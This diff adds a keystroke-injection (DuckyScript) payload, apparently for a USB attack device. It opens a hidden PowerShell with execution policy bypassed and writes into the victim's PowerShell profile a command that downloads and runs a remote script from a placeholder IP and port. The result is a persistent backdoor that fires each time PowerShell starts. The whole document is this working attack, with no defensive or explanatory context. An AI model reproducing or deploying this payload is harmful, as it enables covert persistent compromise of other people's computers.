@@ -1,0 +1,10 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "$d=Split-Path $PROFILE.CurrentUserAllHosts;New-Item $d
+STRING  -ItemType Directory -Force|Out-Null;$q=[char]39;$u='http://#IP#:#PORT#/s.ps1';$l='powershell
+STRING  -w hidden -ep bypass -c '+[char]34+'IEX((New-Object
+STRING  Net.WebClient).DownloadString('+$q+$u+$q+'))'+[char]34;Set-Content
+STRING  $PROFILE.CurrentUserAllHosts $l -Force"
+ENTER
